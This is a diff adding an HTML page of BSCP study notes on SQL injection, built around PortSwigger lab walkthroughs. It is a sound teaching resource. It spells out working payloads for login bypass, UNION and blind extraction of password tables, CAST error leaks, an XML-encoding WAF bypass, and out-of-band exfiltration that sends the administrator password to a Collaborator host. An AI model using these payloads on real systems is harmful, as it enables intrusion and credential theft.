@@ -1,0 +1,614 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>SQL Injection — BSCP Study Notes</title>
+<meta name="description" content="BSCP study notes on SQL injection: detection, UNION attacks, blind SQLi (conditional responses, errors, time delays, OAST), different contexts, second-order SQLi, and prevention.">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link href="https://fonts.googleapis.com/css2?family=Space+Grotesk:wght@500;600;700&family=Inter:wght@400;500;600&family=JetBrains+Mono:wght@400;500;600&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="../assets/style.css">
+</head>
+<body>
+
+<div class="topbar">
+  <div class="brand"><span class="dot"></span>BSCP Study Notes <span class="sub">// module 03</span></div>
+  <nav>
+    <a href="../index.html">Modules</a>
+    <a href="https://portswigger.net/web-security/sql-injection" target="_blank" rel="noopener">Academy source ↗</a>
+  </nav>
+  <button class="menu-btn" aria-label="Toggle contents">☰</button>
+</div>
+<div class="progress-rail"><div class="progress-fill"></div></div>
+
+<div class="page">
+
+  <aside class="toc">
+    <div class="toc-label">On this page</div>
+    <ol>
+      <li class="grp">Basics</li>
+      <li><a href="#what-is-sqli">What is SQL injection</a></li>
+      <li><a href="#detecting">Detecting SQLi</a></li>
+      <li><a href="#locations">Where SQLi can occur</a></li>
+
+      <li class="grp">Retrieving data (visible)</li>
+      <li><a href="#subverting-logic">Subverting app logic</a></li>
+      <li><a href="#union-attacks">UNION attacks</a></li>
+      <li><a href="#column-count">Finding the column count</a></li>
+      <li><a href="#db-syntax">Database-specific syntax</a></li>
+      <li><a href="#string-columns">Finding string-friendly columns</a></li>
+      <li><a href="#retrieving-data">Retrieving data from other tables</a></li>
+      <li><a href="#multiple-values">Multiple values, one column</a></li>
+      <li><a href="#examining-db">Examining the database</a></li>
+
+      <li class="grp">Blind SQL injection</li>
+      <li><a href="#what-is-blind">What is blind SQLi</a></li>
+      <li><a href="#conditional-responses">Conditional responses</a></li>
+      <li><a href="#conditional-errors">Conditional errors</a></li>
+      <li><a href="#verbose-errors">Verbose error messages</a></li>
+      <li><a href="#time-based">Time delays</a></li>
+      <li><a href="#oast">Out-of-band (OAST)</a></li>
+
+      <li class="grp">Beyond the basics</li>
+      <li><a href="#different-contexts">Different contexts &amp; WAF bypass</a></li>
+      <li><a href="#second-order">Second-order SQLi</a></li>
+      <li><a href="#prevention">Prevention</a></li>
+    </ol>
+  </aside>
+
+  <main class="content">
+
+    <div class="module-head">
+      <div class="term-prompt"><span class="p1">root@bscp</span><span class="p2">:~$</span> open modules/sql-injection.md</div>
+      <div class="eyebrow">module 03 · sql injection</div>
+      <h1>SQL Injection</h1>
+      <p class="lede">
+        From a single quote breaking a login form, to blind extraction with
+        nothing but response timing, to a stored payload that goes off weeks
+        later in a completely different feature. The full path: detect, prove,
+        extract, and fix — with the Burp Suite steps for each stage.
+      </p>
+    </div>
+
+    <!-- ============ BASICS ============ -->
+    <section class="topic" id="what-is-sqli">
+      <h2><span class="num">01</span> What is SQL injection</h2>
+      <p class="desc">User input reaching a database query without being kept separate from it.</p>
+      <p>When an app talks to a database, it sends a <strong>SQL query</strong> — an
+      instruction like "give me this data". SQL injection happens when the app
+      takes your input and drops it straight into that query without properly
+      separating it from the query's structure. If you can shape that input,
+      you can reshape the query itself.</p>
+      <ul>
+        <li>Read data you shouldn't be able to — other users' data, or anything else the app's database account can reach.</li>
+        <li>Modify or delete data — sometimes causing permanent damage.</li>
+        <li>In the worst cases, escalate to compromising the underlying server, or cause denial of service.</li>
+      </ul>
+    </section>
+
+    <section class="topic" id="detecting">
+      <h2><span class="num">02</span> Detecting SQLi</h2>
+      <p class="desc">Five techniques, roughly from easiest to most reliable when everything else is quiet.</p>
+      <div class="twrap"><table>
+        <tr><th>Technique</th><th>What you send</th><th>What you look for</th></tr>
+        <tr><td>Single quote</td><td><code>'</code></td><td>Errors or anomalies</td></tr>
+        <tr><td>SQL logic</td><td>Syntax that evaluates back to the original value vs a different one</td><td>Systematic differences in the response</td></tr>
+        <tr><td>Boolean conditions</td><td><code>OR 1=1</code> vs <code>OR 1=2</code></td><td>Different responses between the two</td></tr>
+        <tr><td>Time delays</td><td>Payloads that make the query pause</td><td>Slower response time</td></tr>
+        <tr><td>OAST</td><td>Payloads that trigger a network call out</td><td>An interaction on your Collaborator server</td></tr>
+      </table></div>
+      <p>Burp Scanner can find most SQLi automatically and reliably — but manual testing still matters for understanding root cause and catching what a scanner misses.</p>
+    </section>
+
+    <section class="topic" id="locations">
+      <h2><span class="num">03</span> Where SQLi can occur</h2>
+      <p class="desc">Not just the <code>WHERE</code> clause of a <code>SELECT</code>.</p>
+      <p>That's the most familiar location, but SQLi can turn up in several others:</p>
+      <ul>
+        <li><code>UPDATE</code> statements — in the updated values, or the <code>WHERE</code> clause</li>
+        <li><code>INSERT</code> statements — in the inserted values</li>
+        <li><code>SELECT</code> statements — in the table or column name</li>
+        <li><code>SELECT</code> statements — in the <code>ORDER BY</code> clause</li>
+      </ul>
+      <div class="callout tip"><span class="k">exam tip</span><p>Don't fixate on <code>WHERE</code> clauses — sorting features (<code>ORDER BY</code>) and update forms are common spots people forget to test.</p></div>
+    </section>
+
+    <!-- ============ VISIBLE / UNION ============ -->
+    <section class="topic" id="subverting-logic">
+      <h2><span class="num">04</span> Subverting app logic</h2>
+      <p class="desc">Retrieving hidden data and bypassing a login — the two classic first moves.</p>
+
+      <h3>Retrieving hidden data</h3>
+      <div class="term"><div class="term-bar"><span class="tag">normal query</span></div>
+      <pre>SELECT * FROM products WHERE category = 'Gifts' AND released = 1</pre></div>
+      <p><code>released = 1</code> hides unreleased products. Comment it out:</p>
+      <div class="term"><div class="term-bar"><span class="tag req">payload</span></div>
+      <pre>https://site.com/products?category=Gifts'--</pre></div>
+      <div class="term"><div class="term-bar"><span class="tag res">resulting query</span></div>
+      <pre>SELECT * FROM products WHERE category = 'Gifts'<span class="hl">--' AND released = 1</span></pre></div>
+      <p>Everything after <code>--</code> becomes a comment — the release check is gone. Go further and bypass the category filter too:</p>
+      <div class="term"><div class="term-bar"><span class="tag req">payload</span></div>
+      <pre>?category=Gifts'+OR+1=1--</pre></div>
+      <p><code>OR 1=1</code> is always true, so the query returns every row in the table, regardless of category.</p>
+      <div class="callout warn"><span class="k">be careful with OR 1=1</span><p>Apps often reuse a request's data in more than one query. If your always-true condition reaches an <code>UPDATE</code> or <code>DELETE</code> elsewhere, you could accidentally wipe data you never meant to touch.</p></div>
+
+      <h3>Bypassing a login</h3>
+      <div class="term"><div class="term-bar"><span class="tag">normal query</span></div>
+      <pre>SELECT * FROM users WHERE username = 'wiener' AND password = 'bluecheese'</pre></div>
+      <p>Username <code>administrator'--</code>, blank password:</p>
+      <div class="term"><div class="term-bar"><span class="tag res">resulting query</span></div>
+      <pre>SELECT * FROM users WHERE username = 'administrator'<span class="hl">--' AND password = ''</span></pre></div>
+      <p>The password check is commented out entirely — logging in as <code>administrator</code> needs no password at all.</p>
+
+      <div class="burpcard">
+        <div class="bh">Burp walkthrough</div>
+        <ol class="steps">
+          <li>Send the login/filter request to Repeater.</li>
+          <li>Edit the vulnerable parameter with each payload above, one at a time.</li>
+          <li>Compare responses — look for extra products, or a successful login.</li>
+        </ol>
+      </div>
+    </section>
+
+    <section class="topic" id="union-attacks">
+      <h2><span class="num">05</span> UNION attacks</h2>
+      <p class="desc">Append the results of a completely different query onto the original one.</p>
+      <div class="term"><div class="term-bar"><span class="tag">UNION basics</span></div>
+      <pre>SELECT a, b FROM table1
+UNION
+SELECT c, d FROM table2</pre></div>
+      <p>Two requirements must be met for this to work:</p>
+      <ul>
+        <li>Both queries must return the <strong>same number of columns</strong>.</li>
+        <li>The data types in matching columns must be <strong>compatible</strong>.</li>
+      </ul>
+      <p>So before you can use UNION to pull data out of another table, you need
+      to work out the column count and which columns can hold text — both
+      covered next.</p>
+    </section>
+
+    <section class="topic" id="column-count">
+      <h2><span class="num">06</span> Finding the column count</h2>
+      <p class="desc">Two reliable methods.</p>
+
+      <h3>Method 1 — ORDER BY</h3>
+      <p><code>ORDER BY</code> can reference a column by index number, so you don't need to know any column names:</p>
+      <div class="term"><div class="term-bar"><span class="tag req">increment until it breaks</span></div>
+      <pre>' ORDER BY 1--
+' ORDER BY 2--
+' ORDER BY 3--   <span class="mute">← errors here means there are only 2 columns</span></pre></div>
+      <p>Whatever the error looks like — a real DB error, a generic one, or just no results — the point where behaviour changes tells you the column count.</p>
+
+      <h3>Method 2 — UNION SELECT NULL</h3>
+      <div class="term"><div class="term-bar"><span class="tag req">increment NULLs</span></div>
+      <pre>' UNION SELECT NULL--
+' UNION SELECT NULL,NULL--
+' UNION SELECT NULL,NULL,NULL--</pre></div>
+      <p><code>NULL</code> is used because it's convertible to virtually any data type — it won't cause a type-mismatch error regardless of what a column actually holds. When the count matches, you might see an extra (all-NULL) row appear, or trigger a different kind of error (e.g. a null pointer exception) — or in the worst case, the response looks identical to a wrong-count error, making this method unreliable. Fall back to <code>ORDER BY</code> if that happens.</p>
+
+      <div class="burpcard">
+        <div class="bh">Burp walkthrough</div>
+        <ol class="steps">
+          <li>Send the request to Repeater.</li>
+          <li>Test each payload, incrementing the number, watching for the point where the response changes.</li>
+          <li>For faster testing across many numbers, send to Intruder with the number as the payload position.</li>
+        </ol>
+      </div>
+    </section>
+
+    <section class="topic" id="db-syntax">
+      <h2><span class="num">07</span> Database-specific syntax</h2>
+      <p class="desc">Same idea, different dialect — worth fingerprinting the database early.</p>
+
+      <h3>Oracle needs FROM DUAL</h3>
+      <p>Oracle requires every <code>SELECT</code> to reference a real table. Its built-in
+      <code>DUAL</code> table exists exactly for cases like this:</p>
+      <div class="term"><div class="term-bar"><span class="tag">Oracle</span></div>
+      <pre>' UNION SELECT NULL FROM DUAL--</pre></div>
+
+      <h3>Comment syntax varies</h3>
+      <div class="twrap"><table>
+        <tr><th>Database</th><th>Comment syntax</th></tr>
+        <tr><td>MySQL</td><td><code>-- </code> (needs a trailing space) or <code>#</code></td></tr>
+        <tr><td>Oracle / PostgreSQL / MSSQL</td><td><code>--</code></td></tr>
+      </table></div>
+      <div class="callout tip"><span class="k">tip</span><p>If <code>ORDER BY</code> or UNION testing seems to fail for no reason, check whether it's actually a syntax mismatch (missing <code>FROM DUAL</code>, missing space after <code>--</code>) rather than a wrong column count. Keep the <a href="https://portswigger.net/web-security/sql-injection/cheat-sheet" target="_blank" rel="noopener">SQL injection cheat sheet</a> open for exact syntax per database.</p></div>
+    </section>
+
+    <section class="topic" id="string-columns">
+      <h2><span class="num">08</span> Finding string-friendly columns</h2>
+      <p class="desc">The data you actually want is usually text — find which columns can hold it.</p>
+      <p>Once you know the column count, test each position one at a time, keeping the rest <code>NULL</code>:</p>
+      <div class="term"><div class="term-bar"><span class="tag req">4-column example</span></div>
+      <pre>' UNION SELECT 'a',NULL,NULL,NULL--
+' UNION SELECT NULL,'a',NULL,NULL--
+' UNION SELECT NULL,NULL,'a',NULL--
+' UNION SELECT NULL,NULL,NULL,'a'--</pre></div>
+      <p>A type-mismatch error (e.g. <em>"Conversion failed when converting the varchar value 'a' to data type int"</em>) means that column isn't string-compatible — skip it. No error, and <code>'a'</code> shows up in the response, means that column is a good target for extracted data.</p>
+      <div class="callout tip"><span class="k">why test one at a time</span><p>If you put a string in every column at once and one is incompatible, the whole query errors and you can't tell which column caused it.</p></div>
+    </section>
+
+    <section class="topic" id="retrieving-data">
+      <h2><span class="num">09</span> Retrieving data from other tables</h2>
+      <p class="desc">Now that you know the column count and which ones hold strings, swap in a real query.</p>
+      <div class="term"><div class="term-bar"><span class="tag req">exploit</span></div>
+      <pre>' UNION SELECT username, password FROM users--</pre></div>
+      <p>This assumes you already know the table is called <code>users</code> with columns
+      <code>username</code> and <code>password</code>. Without that knowledge you'd have to
+      guess — or better, enumerate the database structure (see <a href="#examining-db">Examining the database</a>).</p>
+
+      <div class="burpcard">
+        <div class="bh">Lab walkthrough — retrieving data from other tables</div>
+        <p style="color:var(--text-mute); font-size:.88rem; margin-bottom:.6rem;">Goal: log in as <code>administrator</code>.</p>
+        <ol class="steps">
+          <li>Intercept the request that sets the product category filter.</li>
+          <li>Confirm 2 columns, both string-compatible, in one shot: <code>'+UNION+SELECT+'abc','def'--</code></li>
+          <li>Extract the credentials: <code>'+UNION+SELECT+username,+password+FROM+users--</code></li>
+          <li>Find the usernames and passwords in the response, log in as administrator.</li>
+        </ol>
+        <div class="callout tip"><span class="k">why 'abc'/'def', not just 'a'/'a'</span><p>Different values per column let you confirm exactly which column maps to which piece of data — useful once you swap in real column names.</p></div>
+      </div>
+    </section>
+
+    <section class="topic" id="multiple-values">
+      <h2><span class="num">10</span> Multiple values, one column</h2>
+      <p class="desc">When only one column is string-compatible, concatenate.</p>
+      <div class="term"><div class="term-bar"><span class="tag req">Oracle — string concatenation with ||</span></div>
+      <pre>' UNION SELECT username || '~' || password FROM users--</pre></div>
+      <p>Result: <code>administrator~s3cure</code>, <code>wiener~peter</code>, etc. The
+      separator (<code>~</code>, or any character unlikely to appear in real data)
+      lets you split the values back apart when reading the response.</p>
+      <div class="twrap"><table>
+        <tr><th>Database</th><th>Concatenation syntax</th></tr>
+        <tr><td>Oracle / PostgreSQL</td><td><code>||</code></td></tr>
+        <tr><td>MySQL</td><td><code>CONCAT(a, b, c)</code></td></tr>
+        <tr><td>MSSQL</td><td><code>+</code></td></tr>
+      </table></div>
+
+      <div class="burpcard">
+        <div class="bh">Lab walkthrough — retrieving multiple values in a single column</div>
+        <ol class="steps">
+          <li>Confirm 2 columns, only ONE of which is string-compatible: <code>'+UNION+SELECT+NULL,'abc'--</code></li>
+          <li>Concatenate into that one column: <code>'+UNION+SELECT+NULL,username||'~'||password+FROM+users--</code></li>
+          <li>Split each result on <code>~</code>, log in as administrator.</li>
+        </ol>
+      </div>
+    </section>
+
+    <section class="topic" id="examining-db">
+      <h2><span class="num">11</span> Examining the database</h2>
+      <p class="desc">Stop guessing table and column names — ask the database directly.</p>
+
+      <h3>Database type and version</h3>
+      <div class="twrap"><table>
+        <tr><th>Database</th><th>Query</th></tr>
+        <tr><td>Microsoft SQL Server, MySQL</td><td><code>SELECT @@version</code></td></tr>
+        <tr><td>Oracle</td><td><code>SELECT * FROM v$version</code></td></tr>
+        <tr><td>PostgreSQL</td><td><code>SELECT version()</code></td></tr>
+      </table></div>
+      <p>Try each in a UNION payload — whichever doesn't error tells you the database type.</p>
+
+      <h3>information_schema — the database's own map of itself</h3>
+      <p>Available on most databases except Oracle. List all tables:</p>
+      <div class="term"><div class="term-bar"><span class="tag req">list tables</span></div>
+      <pre>SELECT * FROM information_schema.tables</pre></div>
+      <p>Then list the columns of a table you're interested in:</p>
+      <div class="term"><div class="term-bar"><span class="tag req">list columns</span></div>
+      <pre>SELECT * FROM information_schema.columns WHERE table_name = 'Users'</pre></div>
+      <p>This gives exact table names, column names, and data types — bypassing
+      any attempt at "security by obscurity" through randomised naming.</p>
+
+      <div class="burpcard">
+        <div class="bh">Lab walkthrough — listing the database contents (non-Oracle)</div>
+        <ol class="steps">
+          <li>Confirm 2 columns, both string type: <code>'+UNION+SELECT+'abc','def'--</code></li>
+          <li>List tables: <code>'+UNION+SELECT+table_name,+NULL+FROM+information_schema.tables--</code></li>
+          <li>Spot the credentials table (e.g. an obfuscated name like <code>users_abcdef</code>).</li>
+          <li>List its columns: <code>'+UNION+SELECT+column_name,+NULL+FROM+information_schema.columns+WHERE+table_name='users_abcdef'--</code></li>
+          <li>Extract the data: <code>'+UNION+SELECT+username_abcdef,+password_abcdef+FROM+users_abcdef--</code></li>
+          <li>Log in as administrator with the leaked password.</li>
+        </ol>
+        <div class="callout"><span class="k">lesson</span><p>Renaming tables/columns to something unpredictable isn't real protection — <code>information_schema</code> exposes the real structure regardless.</p></div>
+      </div>
+    </section>
+
+    <!-- ============ BLIND SQLI ============ -->
+    <section class="topic" id="what-is-blind">
+      <h2><span class="num">12</span> What is blind SQL injection</h2>
+      <p class="desc">The app is vulnerable, but its response never shows the query result or any error.</p>
+      <p>UNION attacks rely on seeing the injected query's output in the response — so
+      they don't work here. Data can still be extracted, but it takes a different
+      approach: instead of reading an answer, you infer it by asking yes/no
+      questions and watching for <em>some</em> detectable difference.</p>
+    </section>
+
+    <section class="topic" id="conditional-responses">
+      <h2><span class="num">13</span> Conditional responses</h2>
+      <p class="desc">The easiest signal: the app already behaves differently depending on the data.</p>
+      <p>Example: a tracking cookie is used in a query, and the app shows a
+      "Welcome back" message only if a matching row exists:</p>
+      <div class="term"><div class="term-bar"><span class="tag">baseline test</span></div>
+      <pre>…xyz' AND '1'='1   <span class="mute">→ TRUE  → "Welcome back" shown</span>
+…xyz' AND '1'='2   <span class="mute">→ FALSE → "Welcome back" not shown</span></pre></div>
+      <p>Extract a password one character at a time using <code>SUBSTRING</code> (called
+      <code>SUBSTR</code> on some databases) and a comparison:</p>
+      <div class="term"><div class="term-bar"><span class="tag req">binary search on one character</span></div>
+      <pre>...SUBSTRING(Password,1,1) &gt; 'm'   → TRUE  → first letter is after 'm'
+...SUBSTRING(Password,1,1) &gt; 't'   → FALSE → first letter is 'n'..'t'
+...SUBSTRING(Password,1,1) = 's'    → TRUE  → confirmed: 's'</pre></div>
+
+      <div class="burpcard">
+        <div class="bh">Lab walkthrough — blind SQLi with conditional responses</div>
+        <ol class="steps">
+          <li>Confirm the injection: <code>xyz' AND '1'='1</code> vs <code>xyz' AND '1'='2</code>.</li>
+          <li>Confirm the <code>users</code> table exists: <code>xyz' AND (SELECT 'a' FROM users LIMIT 1)='a</code></li>
+          <li>Confirm the administrator row exists: add <code>WHERE username='administrator'</code>.</li>
+          <li>Find the password length by incrementing: <code>...AND LENGTH(password)&gt;N)='a</code> (do this manually in Repeater — the length is short).</li>
+          <li>Extract each character with Intruder: <code>...SUBSTRING(password,1,1)='§a§'...</code></li>
+          <li>Set the payload list to a–z, 0–9. Under <strong>Settings → Grep - Match</strong>, add <code>Welcome back</code> so Burp flags which payload succeeded.</li>
+          <li>Repeat for offsets 2, 3... up to the full password length, then log in.</li>
+        </ol>
+        <div class="callout tip"><span class="k">faster alternative</span><p>A binary search (like the <code>&gt; 'm'</code> example above) needs far fewer requests than trying every character. A Cluster bomb attack with two payload positions (offset + character) can also do the whole thing in one Intruder run.</p></div>
+      </div>
+    </section>
+
+    <section class="topic" id="conditional-errors">
+      <h2><span class="num">14</span> Conditional errors</h2>
+      <p class="desc">For when the app's behaviour never changes — force an error to use as the signal instead.</p>
+      <p>Use <code>CASE</code> to trigger an error only when a condition is true:</p>
+      <div class="term"><div class="term-bar"><span class="tag">the switch</span></div>
+      <pre>SELECT CASE WHEN (1=2) THEN 1/0 ELSE 'a' END   <span class="mute">→ FALSE → no error</span>
+SELECT CASE WHEN (1=1) THEN 1/0 ELSE 'a' END   <span class="mute">→ TRUE  → divide-by-zero error</span></pre></div>
+      <p>Wrap the same idea around a real comparison to extract data:</p>
+      <div class="term"><div class="term-bar"><span class="tag req">character test</span></div>
+      <pre>xyz' AND (SELECT CASE WHEN (Username='Administrator' AND SUBSTRING(Password,1,1)&gt;'m') THEN 1/0 ELSE 'a' END FROM Users)='a</pre></div>
+
+      <div class="burpcard">
+        <div class="bh">Lab walkthrough — blind SQLi with conditional errors (Oracle)</div>
+        <ol class="steps">
+          <li>Test <code>xyz'</code> → error, then <code>xyz''</code> → error disappears. Confirms input affects SQL syntax.</li>
+          <li>Confirm it's really SQL being parsed: <code>xyz'||(SELECT '')||'</code> still errors → try <code>xyz'||(SELECT '' FROM dual)||'</code> → no error. This both fingerprints Oracle (it requires <code>FROM DUAL</code>) and confirms the injection is processed as SQL.</li>
+          <li>Double-check with a deliberately broken query: <code>xyz'||(SELECT '' FROM not-a-real-table)||'</code> → errors as expected.</li>
+          <li>Confirm the <code>users</code> table exists: <code>xyz'||(SELECT '' FROM users WHERE ROWNUM = 1)||'</code></li>
+          <li>Switch to the conditional-error pattern: <code>xyz'||(SELECT CASE WHEN (1=1) THEN TO_CHAR(1/0) ELSE '' END FROM dual)||'</code></li>
+          <li>Confirm the administrator user exists, then find the password length with <code>LENGTH(password)&gt;N</code> (manual, in Repeater).</li>
+          <li>Extract each character with Intruder: <code>SUBSTR(password,1,1)='§a§'</code> — Burp's <strong>Status</strong> column (500 vs 200) tells you which payload succeeded, no Grep-Match setup needed.</li>
+          <li>Repeat per offset, then log in.</li>
+        </ol>
+        <div class="callout"><span class="k">the bigger lesson here</span><p>Blind testing is a scientific process — you build confidence about the database (its type, its syntax requirements) through deliberate control tests, one confirmed fact at a time, before attempting real extraction.</p></div>
+      </div>
+    </section>
+
+    <section class="topic" id="verbose-errors">
+      <h2><span class="num">15</span> Verbose error messages</h2>
+      <p class="desc">Sometimes the database is generous enough to just tell you the data.</p>
+
+      <h3>Errors that leak query structure</h3>
+      <p>A misconfigured database might return something like:</p>
+      <div class="term"><div class="term-bar"><span class="tag res">verbose error</span></div>
+      <pre>Unterminated string literal started at position 52 in SQL SELECT * FROM tracking WHERE id = '''. Expected char</pre></div>
+      <p>This discloses the exact query, table, and column — skip a lot of the
+      guesswork from the previous techniques.</p>
+
+      <h3>CAST() — forcing the error to contain the data</h3>
+      <p><code>CAST()</code> converts one data type to another. Trying to cast text into
+      an incompatible type (like <code>int</code>) can produce an error that includes the
+      value it failed to convert:</p>
+      <div class="term"><div class="term-bar"><span class="tag req">payload</span></div>
+      <pre>CAST((SELECT password FROM users WHERE username='administrator') AS int)</pre></div>
+      <div class="term"><div class="term-bar"><span class="tag res">error — password leaked directly</span></div>
+      <pre>ERROR: invalid input syntax for type integer: "s3cr3tPassw0rd123"</pre></div>
+      <p>One request, full value — far faster than character-by-character extraction. Also useful when a character limit is too tight for a full conditional-response payload.</p>
+
+      <div class="burpcard">
+        <div class="bh">Lab walkthrough — visible error-based SQL injection</div>
+        <ol class="steps">
+          <li>Add a single quote, see the verbose error revealing the query structure.</li>
+          <li>Fix the syntax: <code>'--</code></li>
+          <li>Test <code>CAST()</code> with a harmless value first: <code>' AND CAST((SELECT 1) AS int)--</code> → error: an <code>AND</code> condition needs a boolean, not a raw value.</li>
+          <li>Add a comparison: <code>' AND 1=CAST((SELECT 1) AS int)--</code> → no error.</li>
+          <li>Swap in real data: <code>' AND 1=CAST((SELECT username FROM users) AS int)--</code> → original error reappears — the payload got truncated by a character limit.</li>
+          <li>Free up space by removing the tracking ID's original value entirely: <code>' AND 1=CAST((SELECT username FROM users) AS int)--</code></li>
+          <li>New error: more than one row returned. Fix with <code>LIMIT 1</code>.</li>
+          <li><code>' AND 1=CAST((SELECT username FROM users LIMIT 1) AS int)--</code> → error leaks the first username: <code>"administrator"</code>.</li>
+          <li>Swap <code>username</code> for <code>password</code> in the same query → password leaked. Log in.</li>
+        </ol>
+        <div class="callout tip"><span class="k">the pattern</span><p>Each fix reveals a new, different problem (boolean requirement → character limit → multiple rows). Read every error message carefully and fix one issue at a time rather than guessing a "perfect" payload upfront.</p></div>
+      </div>
+    </section>
+
+    <section class="topic" id="time-based">
+      <h2><span class="num">16</span> Time delays</h2>
+      <p class="desc">For when even errors are handled gracefully and never show up in the response.</p>
+      <p>SQL queries usually run synchronously, so delaying the query delays the
+      HTTP response too. Response time becomes the signal — content-independent
+      and hard for the app to "hide".</p>
+      <div class="twrap"><table>
+        <tr><th>Database</th><th>Delay function</th></tr>
+        <tr><td>MSSQL</td><td><code>WAITFOR DELAY '0:0:10'</code></td></tr>
+        <tr><td>MySQL</td><td><code>SLEEP(10)</code></td></tr>
+        <tr><td>PostgreSQL</td><td><code>pg_sleep(10)</code></td></tr>
+        <tr><td>Oracle</td><td><code>DBMS_LOCK.SLEEP(10)</code> or a heavy query</td></tr>
+      </table></div>
+      <div class="term"><div class="term-bar"><span class="tag">MSSQL example</span></div>
+      <pre>'; IF (1=2) WAITFOR DELAY '0:0:10'--   <span class="mute">→ FALSE → instant response</span>
+'; IF (1=1) WAITFOR DELAY '0:0:10'--   <span class="mute">→ TRUE  → 10 second delay</span></pre></div>
+
+      <div class="burpcard">
+        <div class="bh">Lab walkthrough — time delays (PostgreSQL)</div>
+        <ol class="steps">
+          <li>Confirm the technique: <code>x';SELECT CASE WHEN (1=1) THEN pg_sleep(10) ELSE pg_sleep(0) END--</code> → 10s delay. Then <code>(1=2)</code> → instant.</li>
+          <li>Confirm the administrator user, then find the password length via <code>LENGTH(password)&gt;N</code>, watching for the delay (manual, in Repeater).</li>
+          <li>Send the character-extraction request to Intruder: <code>SUBSTRING(password,1,1)='§a§'</code>, payloads a–z and 0–9.</li>
+          <li><strong>Critical setup:</strong> go to <strong>Resource pool</strong> and set <strong>Maximum concurrent requests to 1</strong>. Concurrent requests would queue behind each other and corrupt the timing measurements.</li>
+          <li>Start the attack. Check the <strong>Response received</strong> column — most rows show a small number (ms); the correct character shows ~10,000ms.</li>
+          <li>Repeat per offset, then log in.</li>
+        </ol>
+        <div class="callout warn"><span class="k">why single-threaded matters</span><p>If Burp fires several requests at once, a slow (sleeping) request can make an otherwise-fast request appear slow too, since it's queued behind it. Single-threaded requests are the only way to get an accurate reading.</p></div>
+      </div>
+    </section>
+
+    <section class="topic" id="oast">
+      <h2><span class="num">17</span> Out-of-band (OAST)</h2>
+      <p class="desc">For queries that run asynchronously — none of the above techniques can even see them.</p>
+      <p>If the app replies to your request immediately, then processes the SQL
+      query afterwards in a background thread, none of content, errors, or
+      timing can tell you anything — the response was already sent before the
+      query even ran. The fix: make the database reach out to a server you
+      control over the network (DNS is usually allowed out of most networks
+      by default), using <strong>Burp Collaborator</strong> to detect and read those interactions.</p>
+
+      <h3>Triggering an interaction (MSSQL)</h3>
+      <div class="term"><div class="term-bar"><span class="tag req">DNS trigger</span></div>
+      <pre>'; exec master..xp_dirtree '//your-id.oastify.com/a'--</pre></div>
+
+      <h3>Exfiltrating data directly in the interaction</h3>
+      <p>Instead of just confirming a lookup happened, build the leaked data into the domain name itself:</p>
+      <div class="term"><div class="term-bar"><span class="tag req">MSSQL — variable + concatenation</span></div>
+      <pre>'; declare @p varchar(1024);
+set @p=(SELECT password FROM users WHERE username='Administrator');
+exec('master..xp_dirtree "//'+@p+'.your-id.oastify.com/a"')--</pre></div>
+      <p>Collaborator logs the full domain that was looked up:</p>
+      <div class="term"><div class="term-bar"><span class="tag res">leaked</span></div>
+      <pre>S3cure.your-id.oastify.com</pre></div>
+      <p>One request, full password — no character-by-character extraction needed.</p>
+
+      <div class="burpcard">
+        <div class="bh">Lab walkthrough — OAST, Oracle (basic trigger)</div>
+        <p style="color:var(--text-mute); font-size:.88rem; margin-bottom:.6rem;">Oracle has no simple built-in like <code>xp_dirtree</code>, so this borrows a technique from XXE (XML External Entity) injection instead — making an XML parser fetch an external URL as a side effect.</p>
+        <ol class="steps">
+          <li>Right-click in Repeater → <strong>Insert Collaborator payload</strong> to generate a unique subdomain.</li>
+          <li>Send: <code>x' UNION SELECT EXTRACTVALUE(xmltype('&lt;?xml version="1.0" encoding="UTF-8"?&gt;&lt;!DOCTYPE root [ &lt;!ENTITY % remote SYSTEM "http://YOUR-SUBDOMAIN/"&gt; %remote;]&gt;'),'/l') FROM dual--</code></li>
+          <li>Poll Collaborator — a DNS interaction confirms the injection reaches the database.</li>
+        </ol>
+      </div>
+
+      <div class="burpcard">
+        <div class="bh">Lab walkthrough — OAST data exfiltration, Oracle</div>
+        <ol class="steps">
+          <li>Same XXE-style payload, but build the password into the URL using Oracle's <code>||</code> concatenation:
+          <code>...SYSTEM "http://'||(SELECT password FROM users WHERE username='administrator')||'.YOUR-SUBDOMAIN/"...</code></li>
+          <li>Insert the Collaborator subdomain, send, then poll — wait a few seconds since the query runs asynchronously.</li>
+          <li>Check the DNS interaction's <strong>Description</strong> tab (or the HTTP interaction's <strong>Host</strong> header) — the password appears as the first part of the domain.</li>
+          <li>Log in with the leaked password.</li>
+        </ol>
+      </div>
+
+      <div class="callout tip"><span class="k">why OAST is often the best choice</span><p>It doesn't depend on content, errors, or timing at all — just a separate network channel. High success rate, plus the ability to exfiltrate a whole value in one shot, is why it's often worth reaching for even when other blind techniques would technically work.</p></div>
+    </section>
+
+    <!-- ============ BEYOND ============ -->
+    <section class="topic" id="different-contexts">
+      <h2><span class="num">18</span> Different contexts &amp; WAF bypass</h2>
+      <p class="desc">SQLi isn't limited to query string parameters — and different formats open up ways to slip past filters.</p>
+      <p>Any input the app turns into a SQL query is a candidate — JSON bodies, XML
+      bodies, headers, cookies. A weak WAF often just scans for SQL keywords in
+      the raw text. If you encode part of the payload in a way the surrounding
+      format supports, the filter may miss it — while the app still decodes it
+      back to the real keyword before it reaches the database.</p>
+      <div class="term"><div class="term-bar"><span class="tag">XML character reference bypass</span></div>
+      <pre>&lt;storeId&gt;999 &amp;#x53;ELECT * FROM information_schema.tables&lt;/storeId&gt;</pre></div>
+      <p><code>&amp;#x53;</code> is the hex hex code for <code>S</code> — invisible to a filter looking
+      for the literal word <code>SELECT</code>, but decoded back to <code>S</code> before the SQL
+      interpreter sees it.</p>
+
+      <div class="burpcard">
+        <div class="bh">Lab walkthrough — filter bypass via XML encoding</div>
+        <ol class="steps">
+          <li>Notice the stock-check feature sends data as XML.</li>
+          <li>Confirm input is evaluated with an inconspicuous test: <code>&lt;storeId&gt;1+1&lt;/storeId&gt;</code> returns stock for a different store.</li>
+          <li>Try a UNION payload directly — it gets blocked by the WAF.</li>
+          <li>Install the <strong>Hackvertor</strong> BApp. Highlight the payload → right-click → <strong>Extensions → Hackvertor → Encode → hex_entities</strong> (or dec_entities).</li>
+          <li>Resend — the encoded payload passes the WAF, and the app still executes it correctly.</li>
